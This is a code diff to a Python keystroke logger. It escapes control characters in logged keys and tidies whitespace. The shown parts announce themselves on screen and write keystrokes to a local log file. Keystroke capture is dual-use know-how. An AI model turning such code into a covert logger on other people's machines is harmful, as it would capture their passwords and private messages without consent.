@@ -11,10 +11,12 @@ def get_timestamp():
 
 
 def format_key_event(key, timestamp=None):
-    """Format a key event safely, handling dead keys where key.char is None."""
+    """Format a key event safely, neutralizing dead keys and control characters."""
     ts = timestamp or get_timestamp()
     char = getattr(key, "char", None)
     if char is not None:
+        if any(ord(ch) < 32 or ord(ch) == 127 for ch in str(char)):
+            return f"[{ts}] Special key pressed: {char!r}\n"
         return f"[{ts}] Key pressed: {char}\n"
     key_name = str(key).replace("Key.", "")
     return f"[{ts}] Special key pressed: {key_name}\n"
@@ -50,20 +52,20 @@ def main():
     print(f"[+] Logging keystrokes to: {os.path.abspath(LOG_FILE)}")
     print("[+] Press ESC to stop the keylogger\n")
     print("Starting in 3 seconds... (Press Ctrl+C to cancel)")
-    
+
     import time
     time.sleep(3)
-    
+
     # Create/append to log file with header
     with open(LOG_FILE, "a", encoding="utf-8") as f:
         f.write(f"\n{'='*50}\n")
         f.write(f"Keylogger Session Started: {get_timestamp()}\n")
         f.write(f"{'='*50}\n\n")
-    
+
     # Start listening to keyboard events
     with keyboard.Listener(on_press=on_press, on_release=on_release) as listener:
         listener.join()
-    
+
     print("\n[+] Keylogger stopped successfully!")
     print(f"[+] Check {LOG_FILE} for logged keystrokes.")
 
